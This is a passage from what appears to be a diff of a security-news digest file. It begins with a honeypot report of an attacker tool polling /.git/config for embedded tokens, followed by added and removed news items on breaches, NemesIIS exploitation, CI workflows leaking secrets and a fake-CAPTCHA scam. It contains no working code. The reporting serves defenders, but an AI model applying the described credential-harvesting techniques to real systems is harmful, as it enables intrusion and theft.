 On October 17, the attacker opened a session with the honeypot’s MCP interface by sending a standard JSON-RPC initialize request. The request declared protocol version 2025-06-18 and identified the client as “mooncrack”, version 1.0. This is the same name as the sk-mooncrack token sprayed on October 11, which suggests that the name Mooncrack comes from the attacker’s own tooling. A well-formed handshake would also be consistent with tooling that speaks like MCP natively, rather than one that simply posts payloads at MCP endpoints.
 
 Starting about 10 minutes after the handshake, the attacker began requesting /.git/config at a median interval of 44 minutes, or 32 to 33 requests a day, for a total of 399 requests. The targeted file can reveal a repository’s remote addresses and any credentials embedded in them, such as GitHub personal access tokens. The regular spacing is consistent with the scheduled scanning seen on October 15 and 16 and points to automated collection.
-
-### [Kids' card details caught up in HyperJar payment processor breach](https://www.theregister.com/security/2026/12/17/kids-card-details-caught-up-in-hyperjar-payment-processor-breach/5317049)
-2026-12-17 · The Register Security
-Evidence: press · single source · full text
-
-> This week, Spanish electronic payment platform Redsys also disclosed a cyberattack, which it first spotted on November 30
-
-HyperJar has warned customers that a breach at its third-party card processor exposed personal information and card details belonging to adults and children. The prepaid card provider, which offers cards for under-16s linked to a parent's account, notified all customers on December 14 but has not disclosed how many were affected. HyperJar says its own systems were not breached. Parents whose children's data was accessed have been notified. HyperJar told The Register the exposed information included names, home and email addresses, telephone numbers, and "some card details." The company says it has found no evidence that CVVs or PINs were accessed. Affected customers who contacted us with copies of the email notification they received from the company confirmed that the card details include the card number and expiry date. The email also confirmed that the same personal data points were exposed for both parents and children. "Importantly, your child's date of birth was not accessed, so their data cannot be identified as belonging to a child," the email stated. The unidentified payment processor informed HyperJar of the breach on December 12, at which point the prepaid card provider temporarily halted card payments and transfers before notifying customers on December 14. In its statement, HyperJar said account transfers and chip-and-PIN payments are now re-enabled, as is in-store Apple Pay and Google Pay functionality. Online purchases will return, but HyperJar did not specify when. The company also said that it has no evidence to suggest that accounts were accessed or fraudulent transactions were authorized on customers' cards. "Money in HyperJar accounts is held with a regulated e-money company and is unaffected," it said. "Any unauthorized payments made on a customer card are refunded in full. "We appreciate that this has impacted some customers' ability to use their cards and move money and we apologise for the concern and inconvenience this has caused. "HyperJar customers have been emailed with information about what has happened and advice on spotting phishing and other scams." It warned customers to be wary of suspicious communications requesting more details from account holders, including children, and advised parents to educate their kids on the risks of phishing. HyperJar declined to identify the breached payment processor that exposed the data, but it's not the first organization in the past week to be affected by similar incidents. Three airlines disclosed data breaches on December 11, owing to a break-in at payment provider APEXX. Ryanair was the worst affected, with around 500,000 customers' data exposed, followed by Jet2 with 75,000. The breach nicked Virgin Atlantic too, although only around 100 fliers had their information compromised. This week, Spanish electronic payment platform Redsys also disclosed a cyberattack, which it first spotted on November 30. Responsible for handling around 21.55 billion transactions per year, Redsys is Spain's primary payment processor. Local media reported that the attack affected roughly 500,000 payment cards – 397,000 domestic and 103,000 international. In its December 14 disclosure, Redsys said it had detected no fraudulent activity resulting from the incident. Separately, El Confidencial reported that fraudulent payment attempts worth €200 million to €300 million had been detected and blocked. ®
 
 ### [Inside the AI deepfake tool that turns your photos into nudes](https://www.malwarebytes.com/blog/threat-intel/2026/12/inside-the-ai-deepfake-tool-that-turns-your-photos-into-nudes)
 2026-12-17 · Malwarebytes Labs
@@ -7547,6 +7651,32 @@ Graham Cluley
 
 Graham Cluley is an award-winning keynote speaker who has given presentations around the world about cybersecurity, hackers, and online privacy. A veteran of the computer security industry since the early 1990s, he wrote the first ever version of Dr Solomon's Anti-Virus Toolkit for Windows, makes regular media appearances, and hosts the popular "Smashing Security" podcast. Follow him on TikTok, LinkedIn, Bluesky and Mastodon, or drop him an email.
 
+### [Scam bells are ringing.](https://thecyberwire.com/podcasts/hacking-humans/415/notes)
+2026-12-17 · The CyberWire
+Evidence: press · single source · full text
+
+> This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social...
+
+This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social engineering scams, cybersecurity threats, and criminal schemes making headlines. Maria Varmazis looks at Google’s latest advisory on holiday-season scams and the steps the company recommends to help people recognize and avoid fraud. Joe Carrigan takes a break from the usual scam warnings to share three stories of scammers facing consequences, including a phone scammer convicted of targeting older Americans, an FBI operation that seized nearly $17 billion and helped rescue more than 2,200 human trafficking victims, and seven people charged in an alleged gold scam that defrauded older adults of nearly $1 million. Rob Allen explores a ClickFix attack that uses a fake CAPTCHA prompt to trick victims into executing malicious commands and compromising their own computers. And our Catch of the Day comes from listener Mick.
+
+Resources and links to stories:
+
+Our latest fraud and scams advisory
+
+Former Georgia Resident Convicted in Phone Scam Targeting Older Americans
+
+FBI seizes nearly $17B in historic crackdown on global scam networks targeting Americans
+
+7 charged in nearly $1M gold scam targeting older adults, including $750K from Texas man
+
+Fake CAPTCHA (ClickFix) Attack Chain Leads to Enterprise‑Wide Malware Infection in Organisations
+
+⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
+
+### [UAE, Saudi Institutions Targeted by Hackers for Hire](https://www.darkreading.com/cyberattacks-data-breaches/uae-saudi-institutions-hackers-hire)
+2026-12-17 · Dark Reading
+Evidence: press · 2 sources · no text
+
 ### [AI Phishing in 2027: Four Predictions for Security Leaders](https://cofense.com/blog/ai-phishing-in-2027-four-predictions-for-security-leaders)
 2026-12-17 · Cofense Blog
 Evidence: first-party · single source · full text
@@ -7674,40 +7804,6 @@ Why is third-party risk important to phishing defense? A successful phishing att
 How can employees recognize AI-generated phishing emails? Employees should verify unexpected or sensitive requests through established communication channels and report suspicious messages. Traditional indicators such as poor grammar and incorrect branding are becoming less dependable.
 
 Can AI alone stop phishing attacks? AI automation can help security teams detect and respond to phishing at scale, but unfamiliar threats can still bypass automated defenses. Human oversight and employee-reported threats help identify and address these gaps.
-
-### [Scam bells are ringing.](https://thecyberwire.com/podcasts/hacking-humans/415/notes)
-2026-12-17 · The CyberWire
-Evidence: press · single source · full text
-
-> This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social...
-
-This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social engineering scams, cybersecurity threats, and criminal schemes making headlines. Maria Varmazis looks at Google’s latest advisory on holiday-season scams and the steps the company recommends to help people recognize and avoid fraud. Joe Carrigan takes a break from the usual scam warnings to share three stories of scammers facing consequences, including a phone scammer convicted of targeting older Americans, an FBI operation that seized nearly $17 billion and helped rescue more than 2,200 human trafficking victims, and seven people charged in an alleged gold scam that defrauded older adults of nearly $1 million. Rob Allen explores a ClickFix attack that uses a fake CAPTCHA prompt to trick victims into executing malicious commands and compromising their own computers. And our Catch of the Day comes from listener Mick.
-
-Resources and links to stories:
-
-Our latest fraud and scams advisory
-
-Former Georgia Resident Convicted in Phone Scam Targeting Older Americans
-
-FBI seizes nearly $17B in historic crackdown on global scam networks targeting Americans
-
-7 charged in nearly $1M gold scam targeting older adults, including $750K from Texas man
-
-Fake CAPTCHA (ClickFix) Attack Chain Leads to Enterprise‑Wide Malware Infection in Organisations
-
-⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
-
-### [UAE, Saudi Institutions Targeted by Hackers for Hire](https://www.darkreading.com/cyberattacks-data-breaches/uae-saudi-institutions-hackers-hire)
-2026-12-17 · Dark Reading
-Evidence: press · 2 sources · no text
-
-### [Redis recovering after attackers creamed creds, boosted backups](https://www.theregister.com/security/2026/12/17/redis-recovering-after-attackers-creamed-creds-boosted-backups/5317186)
-2026-12-17 · The Register Security
-Evidence: press · single source · full text
-
-> Database developer and host Redis has revealed attackers made off with backup data belonging to 26 users, after first stealing credentials and doing nasty things inside some of...
-
-Database developer and host Redis has revealed attackers made off with backup data belonging to 26 users, after first stealing credentials and doing nasty things inside some of its GitHub repositories. The company’s incident report, penned by CISO Riaz Lakhani, recounts how on December 13 an attacker “gained access to a service we use to manage software test results.” “Later that day, the attacker used a compromised access key to read stored credentials,” he added. On December 14, the miscreant used GitHub Actions to run unauthorized code on Redis build and test systems and used compromised GitHub tokens to add malicious workflows to public and internal Redis repositories. Nine of those repos were public and Redis says they “include projects that provide Redis Search, RedisJSON, and Redis Time Series features in Redis 8 and Redis Stack.” “The workflows were designed to expose credentials through job logs or files committed to temporary branches.” They also “exposed credentials in job output and, in some repositories, wrote them to files,” Redis revealed. The attacker also “read files in storage we use to distribute Redis Software.” Redis found “no writes or deletions.” Along the way, Redis found the raiders “retrieved 8.4 MB of backup data from a small set of 26 entry-level Redis databases purchased through third-party services in Redis-managed storage.” Security vendor Aikido summarized the attack as follows: “In the public repos, the workflows had access to every CI/CD secret available to them, including AWS and EC2 keys, GitHub App private keys, a crates.io publish token for the jsonpath_rs crate, and AI API keys.” Redis has now replaced the Open Source Redis signing key and created separate signing keys for APT. It’s also revoked the compromised GitHub tokens and has begun rotating the Redis APT repository signing key. “We are improving our security posture further by generating signatures in AWS Key Management Service (AWS KMS), which keeps the private signing keys out of GitHub Actions,” Lakhani wrote. The good-ish news is that Redis hasn’t spotted any tampering with its Redis packages or container images, but it’s still reviewing releases. Aikido advises users to “keep automatic upgrades of Redis software suspended and stay pinned to versions released before 14 December.” The incident has created extra work for users who install or update Redis from packages.redis.io. The company says they’ll need to remove the old key and configure the replacement before future installs or updates. The company hasn’t offered any info about the attackers and whether they are humans or agents, or how they made their initial intrusion. ®
 
 ### [CERT-In named an AI attacker. Here is what it does before the money moves. by Lucie Cardiet](https://www.vectra.ai/blog/cert-in-named-an-ai-attacker-here-is-what-it-does-before-the-money-moves)
 2026-12-17 · Vectra AI Blog · Vectra AI
@@ -8898,7 +8994,7 @@ This presentation was featured live at LABScon 2026, an immersive 3-day conferen
 Keep up with all the latest on LABScon here.
 
 ### [You can't leak an OIDC token your Worker never sees: OIDC bindings for Workers](https://blog.cloudflare.com/oidc-workers-bindings/)
-2026-12-16 · Cloudflare Security · Cloudflare
+2026-12-16 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > If either token leaks, an attacker may be able to use it before it expires
@@ -9605,14 +9701,6 @@ Obviously, the practitioners are going to get it. They are going to take in all 
 
 Want to see more? Watch the full interview, and don’t forget to subscribe to our YouTube channel for future episodes of Humans of Talos.
 
-### [Downing Street's 'first' Russian cyberattack claim needs some explaining](https://www.theregister.com/security/2026/12/16/downing-streets-first-russian-cyberattack-claim-needs-some-explaining/5316656)
-2026-12-16 · The Register Security
-Evidence: press · single source · full text
-
-> The same must be true for the NCSC's founding chief exec, Ciaran Martin, who around the same time said Russia had launched attacks on the UK media, telecoms companies, and the...
-
-Downing Street has described a Russian cyberattack on Britain's energy sector as the first of its kind – leaving an awkward question about the previous Russian intrusions the government itself has publicly documented. The UK and Poland announced the attribution on Monday. Downing Street described it as "the first-known offensive cyber-attack against Britain by the Russian state." The announcement did not identify the target organization in the UK's energy sector, and assured the public that the impact was "limited," and in no way threatened the country's energy supply. Burnham said the FSB's Center 16 offensive cyber unit was "almost certainly" responsible for the attack, the same outfit that carried out an attack on Poland's energy grid last year – an incident the UK and EU formally attributed to Russia. "Russian aggression doesn't stop at Ukraine's borders," said Burnham as he arrived for the G20 summit this week. "This cyberattack on our energy sector shows the lengths the Kremlin is willing to go to. "We will not tolerate state-backed attacks on our critical infrastructure or on our allies. "Today I'm making it clear that we can see exactly what Russia is doing, and we are working with our allies here in Miami and beyond to ensure it pays a price." The announcement was accompanied by UK sanctions [PDF] on FSB Center 16. Downing Street's "first-known" framing is difficult to reconcile with previous official accounts without a clearer explanation of what makes this attack different. This is not the first Russian cyber activity against British targets that the UK has publicly attributed to Moscow. The possible distinction lies in Downing Street's use of "offensive" – whether it means an operation intended to disrupt systems, rather than steal information or establish access. The announcement does not explain. "Russia's FSB Centre 16 almost certainly behind an offensive cyber-attack targeting Britain’s energy sector in June, the first known of its kind by the Russian state against the UK " Downing Street said. A familiar foe If this was indeed a novel case, as Number 10 said, former foreign secretary Boris Johnson must have been referring to different types of cyberattack when he said the UK was prepared to retaliate against Russia nearly a decade ago. The same must be true for the NCSC's founding chief exec, Ciaran Martin, who around the same time said Russia had launched attacks on the UK media, telecoms companies, and the energy sector. A government factsheet first published in 2022 and updated in 2023 explicitly attributes malicious cyber activity against UK companies associated with the energy sector in April 2017 to FSB Center 16. In that case, it must have been a different Russia, or a different energy sector, then? Nor were previous Russian operations entirely without destructive consequences in Britain. In 2018, the government publicly attributed NotPetya to the Russian military and confirmed that it had affected UK companies. Its primary targets were in Ukraine, however – another possible distinction from an attack directed specifically at Britain. There is no doubt among those in cybersecurity circles that Russia has previously launched cyberattacks on UK targets, including critical national infrastructure. Since at least 2020, when it was first avowed, the UK's National Cyber Force, its secretive offensive cyber unit, has been tasked with countering cyber threats in the UK. It does not publicly reveal anything about its capabilities or much at all about past operations, but it seems likely that Russia's activity in cyberspace comprises a sizable body of the work undertaken by its staff. You don't send experts plucked from British intelligence and the military to a dedicated cyber unit not to deal with the work of a country that "currently represents the most audacious cyber threat to the UK," as the NCSC recently put it. Indeed, it would be foolish to assume that the UK has only now been added as a strategic priority for Russia's cyber soldiers, when in recent years Moscow has been officially fingered for various high-profile attacks on its allies. From the 2016 US election and NotPetya, to water facilities in the US and EU, and as mentioned again this week, the attack on Poland's power grid in 2025, Russia is a highly active offensive cyber operator. Even more recently, and a month after the nondescript attack on the energy sector, the UK unveiled sanctions against 24 individuals and entities thought to be behind destructive cyber and hybrid operations executed on behalf of Russia's intelligence services. The UK government did not respond to our requests for clarification on what aspect of Russia's June cyberattack on the energy sector distinguished it from those previously disclosed by British officials. Responding to Burnham's announcement on Monday, the Russian Embassy in London denied Moscow's involvement in the attacks, describing the claims as "groundless," and the UK's timing of the announcement as "yet another unfriendly step." ®
-
 ### [Nine in 10 Companies Report a Printer Compromise](https://www.infosecurity-magazine.com/news/nine-10-companies-report-printer/)
 2026-12-16 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -10013,21 +10101,13 @@ Because sender familiarity is not a reliable indicator in this industry, the mos
 
 Finally, organizations should write down a response plan before it is needed, with contacts at their bank, the receiving bank, the FBI, and IC3 (the FBI’s Internet Crime Complaint Center). Speed matters, because recovery odds are higher when the receiving bank is alerted within a couple of days. Victims should contact their financial institution immediately and file an IC3 complaint regardless of the amount lost.
 
-### [Security vendor Trend Micro’s Japanese operation succumbs to NemesIIS attack](https://www.theregister.com/security/2026/12/16/security-vendor-trend-micros-japanese-operation-succumbs-to-nemesiis-attack/5316920)
-2026-12-16 · The Register Security · TrendAI
-Evidence: press · single source · full text
-
-> We’re asking because security vendor Trend Micro has fallen victim to an attacker who exploited the so-called NemesIIS bug, the critical-rated flaw in Microsoft’s IIS and
-
-What’s the best metaphor here? A plumber with a leaky tap? Shoemaker’s children running around barefoot? Or perhaps a Reg reader with flaky Wi-Fi at home? We’re asking because security vendor Trend Micro has fallen victim to an attacker who exploited the so-called NemesIIS bug, the critical-rated flaw in Microsoft’s IIS and .NET Framework. On Tuesday, the Tokyo-headquartered company revealed unknown attackers exploited the flaw on one server and gained access to a partner portal. The attacker stole partner company names, usernames, email addresses, and passwords. The security company quickly changed all partners’ passwords and says it has found no unauthorized logins. Other Trend Micro customers may have something to worry about, too, as machine translation of the company’s announcement states “some customers” are also impacted. The document also includes a request for customers to consider changing any passwords they re-use, and to be careful of suspicious emails that might be impersonation attempts. While it’s obviously embarrassing for a security company to get hacked, this incident is also an example of how hard it is to defend infrastructure these days because Trend Micro says it identified “over 50,000 assets” that are susceptible to NemesIIS attacks and “immediately implemented defensive measures.” The post says Trend Micro also “detected and contained attack attempts at an early stage.” The company might take a little comfort in the fact that it is far from alone in having been nipped by NemesIIS. On Wednesday, rival security outfit Huntress said it’s spotted 2,945 organizations fall victim to attacks. Organizations including NASA and the US Department of Energy have also been the target of successful exploitation attempts. The outlook is grim for the unpatched because researchers have detected a worm named NemesIIS Autohunt that automates the process of finding exposed systems and then infecting them. ®
-
 ### [Booz Allen Hamilton (BAH) Unveils AI Cyber Defense Index As Attack Tools Outpace Defense](https://news.google.com/rss/articles/CBMimwFBVV95cUxNSWs2RkNZTm5GNUFYTXFqQnZ2bXlGc2h1bzF4eXNpSnBqVnZlWG80Z29QZ1NUeUk2RzUwWU5wTXhxZTY0SmEwTVpMUEFBdkhRZVBYZUtrZExHRnFMWTd4SmRGbHFpWW5XdFZFbllFWDZZV1h2U2FCcGJ4X1dnVmFxOFZRbENKVWllZDhVVG5GRHZQRVdZZTIxUkdPRQ?oc=5)
 2026-12-16 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
 ### [AI Attack Tools are Making Margin Calls on Tech Debt](https://krebsonsecurity.com/2026/12/ai-attack-tools-are-making-margin-calls-on-tech-debt/)
 2026-12-16 · Krebs on Security
-Evidence: press · single source · full text
+Evidence: press · 2 sources · full text
 
 > Security experts warn these attack platforms help to streamline and speed up intrusions, and that cybercriminals are finding rampant success with them not by exploiting novel...
 
@@ -10700,14 +10780,6 @@ Datadog Security Labs: NemesIIS exploitation and detection
 ### [Booz Allen, IRS Hit With Another Suit Over Littlejohn Tax Leak](https://news.google.com/rss/articles/CBMirAFBVV95cUxOSFVQd2huTTZvMnlNMFNUVHlsMXBTc1NQYTF2VDVrc0dwS2FKTGI3Q2lQVU1odGVoblZHcVFjX0pPQUtGVzcwVDhycVZNMzA1WDB1WXFYdjRVSmQ4enJ2OFJfQWVPTEQ5QTg0UnFzcTk5Y09sNHpFNWtsYng1a3BhVFhOOW5HbmNBbUpkWEM4R3FXbGlydFdDczFHMExUUkdnTEs4QnlWNFlFQ1ps?oc=5)
 2026-12-15 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
-
-### [Mailbird tells Windows users to reinstall OS after malware found in official downloads](https://www.theregister.com/security/2026/12/15/mailbird-tells-windows-users-to-reinstall-os-after-malware-found-in-official-downloads/5316702)
-2026-12-15 · The Register Security
-Evidence: press · single source · full text
-
-> However, Mailbird is recommending that customers whose computers were infected go one step further and perform a clean installation of Windows, since removing the malware...
-
-Email client maker Mailbird is advising some Windows users to reinstall their operating system after hackers slipped malware into its official software downloads and in-app updates. In a security advisory, the company said Windows x64 installation and update packages for version 4.38.2 of Mailbird Next, its newer email client, had been modified to include malware. The dodgy downloads and their legitimate counterparts both carried the 4.38.2 version number, so running that version doesn't necessarily mean a user's machine is infected. Mailbird says it has notified all potentially affected customers, but hasn't said how many there are and didn’t respond to The Register’s questions. Mac and mobile users escaped the attack. The company released version 4.39.1, which automatically checks for and removes the identified malware and displays an in-app security alert if it finds anything nasty lurking on the machine. However, Mailbird is recommending that customers whose computers were infected go one step further and perform a clean installation of Windows, since removing the malware doesn't rule out the possibility that attackers made other changes to their machines. The malware appears to have given whoever was behind the attack a foothold on infected computers rather than being designed specifically to pilfer emails. "It was a broad access malware and not specifically targeting Mailbird email/data," the company said. "We cannot confirm whether that potential access was used on any individual computer." Affected customers are also being advised to change passwords for email and other sensitive accounts from a separate, trusted device, revoke active sessions and app passwords where possible, and review which applications have access to their accounts. Mailbird said it removed the compromised downloads from their original URLs and notified Cloudflare and the relevant DNS providers in an effort to disrupt the malware's communications. The company has also published two domains associated with the malware and the SHA-256 hash of the tampered installer to help enterprise security teams identify potentially compromised machines. It cautioned, however, that connections to the primary malware domain aren't necessarily evidence of data theft, and that an absence of such connections in logs doesn't rule out compromise. While Mailbird says it has investigated the root cause of the incident, reverse-engineered the malware, and introduced additional security measures, it hasn't publicly explained how the attackers were able to tamper with its software packages in the first place, or how long the malicious downloads were available. Mailbird did not respond to The Register's questions. For Mailbird, customers who dutifully kept their software up to date, the prospect of reinstalling an entire operating system as a result is a particularly bitter pill to swallow. ®
 
 ### [Bex Supply Chain Attack Dumps Production Secrets Into Public GitHub Actions Logs](https://thehackernews.com/2026/12/bex-supply-chain-attack-dumps.html)
 2026-12-15 · The Hacker News
@@ -14555,14 +14627,6 @@ Defending the inbox against prompt injection attacks | Microsoft Defender for Of
 
 The post Agentic offensive framework used in software supply chain attack affecting hundreds appeared first on Microsoft Security Blog.
 
-### [Cops seize $3M in ransoms, disrupt 300+ servers and domains in Akira crackdown dubbed 'Operation Dystopia'](https://www.theregister.com/cyber-crime/2026/12/14/cops-seize-3m-in-ransoms-disrupt-300-servers-and-domains-in-akira-crackdown-dubbed-operation-dystopia/5316494)
-2026-12-14 · The Register Security
-Evidence: press · 4 sources · full text
-
-> The ransomware group, believed to be based in Russia, has carried out at least 1,830 confirmed attacks in the US, targeting school districts, hospitals, financial institutions,...
-
-International police seized millions of dollars in cryptocurrency and disrupted more than 300 servers and domains used by notorious ransomware gang Akira. The Russia-linked crew has targeted tens of thousands of businesses and critical infrastructure providers across Europe, North America, and Asia. The years-long effort, dubbed Operation Dystopia, culminated in a series of actions on December 9, including the arrest of one suspect in Romania who is believed to be a bulletproof hosting provider for Akira and other cybercrime groups. Law enforcement and judicial authorities also imaged more than 750 servers and sent more than 600 notifications to internet service providers about additional servers suspected of being used by Akira in violation of the providers’ terms of service. US authorities seized about $3 million in ransom payments, and beginning in November 2025, started to notify more than 1,650 victims worldwide, including more than 1,000 in America, that they were being targeted by Akira, allowing dozens of US victims to avoid the costs of encryption. The ransomware group, believed to be based in Russia, has carried out at least 1,830 confirmed attacks in the US, targeting school districts, hospitals, financial institutions, and critical infrastructure. As of December, the FBI estimates that American victims had paid roughly $400 million in ransom demands. “The Akira ransomware group profited from a widespread cyber extortion campaign that impacted victims around the world,” FBI Cyber Branch chief Brett Leatherman said in a statement on Monday. “Alongside our partners, the FBI disrupted key infrastructure used by Akira, seized over $3 million in cryptocurrency, and warned more than 1,000 potential victims, allowing dozens to avoid encryption.” Law enforcement and judicial authorities from Finland, France, Germany, Italy, Japan, the Netherlands, Poland, Romania, Sweden, Switzerland, the UK, and the US participated in Operation Dystopia, along with support from private-sector security shops Bitdefender, Intel 471, Group-IB, and Qintel. Akira has been active since March 2023. It’s one of the many splinter groups that emerged after Conti disbanded in 2022, and has remained one of the most prolific ransomware gangs ever since. The group has amassed nearly $241 million in ransomware proceeds since September 2025 and has targeted more than 12,000 victim organizations worldwide since its inception, according to Europol. ®
-
 ### [Strengthening Threat-Informed Defense with MITRE ATT&CK and ATLAS](https://feeds.fortinet.com/~/976803398/0/fortinet/blogs~Strengthening-ThreatInformed-Defense-with-MITRE-ATTCK-and-ATLAS)
 2026-12-14 · Fortinet Blog · Fortinet
 Evidence: first-party · single source · full text
@@ -14958,14 +15022,6 @@ Something feel off? Check it before you click.
 Malwarebytes Scam Guard helps you analyze suspicious links, texts, and screenshots instantly.
 
 Available with Malwarebytes Premium Security for all your devices, and in the Malwarebytes app for iOS and Android.
-
-### [Microsoft's NemesIIS nightmare deepens as ransomware crews pile in](https://www.theregister.com/cyber-crime/2026/12/14/microsofts-nemesiis-nightmare-deepens-as-ransomware-crews-pile-in/5316408)
-2026-12-14 · The Register Security
-Evidence: press · 2 sources · full text
-
-> Microsoft's NemesIIS vulnerability is now being exploited to deploy ransomware, while separate research suggests dozens of US government organizations have already fallen victim...
-
-Microsoft's NemesIIS vulnerability is now being exploited to deploy ransomware, while separate research suggests dozens of US government organizations have already fallen victim to attacks exploiting the critical flaw. Palo Alto Networks' Unit 42 researchers revealed over the weekend that an attacker had exploited the vulnerability to deploy Sorry ransomware, a strain that emerged earlier this year, on an unpatched Microsoft Exchange server the security firm was running as a honeypot. The attack requires little in the way of hands-on work from the crooks, with file encryption potentially beginning within seconds of successful exploitation. The ransomware runs in memory using legitimate Microsoft processes, making it harder for security tools that rely on file-based detection to spot. Unit 42, which sighted a second deployment of Sorry ransomware over the weekend, warned that the attack could disrupt a number of Exchange services, including Outlook on the web. The researchers have also seen crooks exploiting NemesIIS for purposes other than extortion, including attempts to install cryptocurrency miners and gain a more permanent foothold on vulnerable servers. Meanwhile, researchers at threat intelligence firm SOCRadar have uncovered evidence suggesting US government systems were compromised within hours of proof-of-concept exploit code becoming publicly available last Wednesday. One attacker left their own server exposed to the internet, giving researchers access to logs detailing their apparent hacking successes. SOCRadar's initial analysis identified apparent compromises of 83 hosts across 65 organizations, including 44 US local government organizations, 10 state bodies, and 10 federal entities. Among the apparent victims are federal court units and systems belonging to the departments of Energy and the Interior. The remaining organization is an unnamed foreign ministry. The attacker appears to have obtained SYSTEM-level privileges – the highest level of access on a Windows machine – on 25 of those hosts. In an update, SOCRadar raised the count to 92 hosts with webshells across 78 organizations, with SYSTEM-level execution recorded on 38 hosts. Including systems where code executed but no webshell could be written, the attacker's records indicated compromises across 96 organizations. Military systems and defense contractors also appear on the attacker's target lists, although SOCRadar found no evidence in the logs that these attempts were successful. The researchers warned that the figures come from the attacker's own records and have not been independently verified. There are also indications that the attacker may have had some AI assistance. SOCRadar said the way the operator organized their tasks was consistent with the use of an AI agent, although neither the operator's identity nor the involvement of AI has been conclusively established. Microsoft patched NemesIIS, tracked as CVE-2026-142748 and assigned a CVSS severity score of 9.8, as part of last week's Patch Tuesday release. The flaw allows an unauthenticated attacker to remotely execute code on vulnerable servers running classic ASP.NET. The bug was jointly reported to Redmond by Searchlight Cyber and OpenAI on December 2. By 